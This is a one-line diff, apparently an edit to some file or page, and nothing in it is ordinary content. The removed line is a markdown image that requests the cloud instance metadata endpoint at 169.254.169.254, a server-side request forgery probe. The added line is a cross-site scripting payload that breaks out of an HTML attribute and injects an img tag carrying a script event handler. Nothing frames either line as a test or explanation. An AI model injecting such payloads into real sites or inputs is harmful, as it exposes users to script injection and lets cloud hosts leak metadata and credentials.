@@ -1,1 +1,1 @@
-![dfdf](http://169.254.169.254/metadata/v1/maintenance)
+"><img src=x onload=prompt(1)>
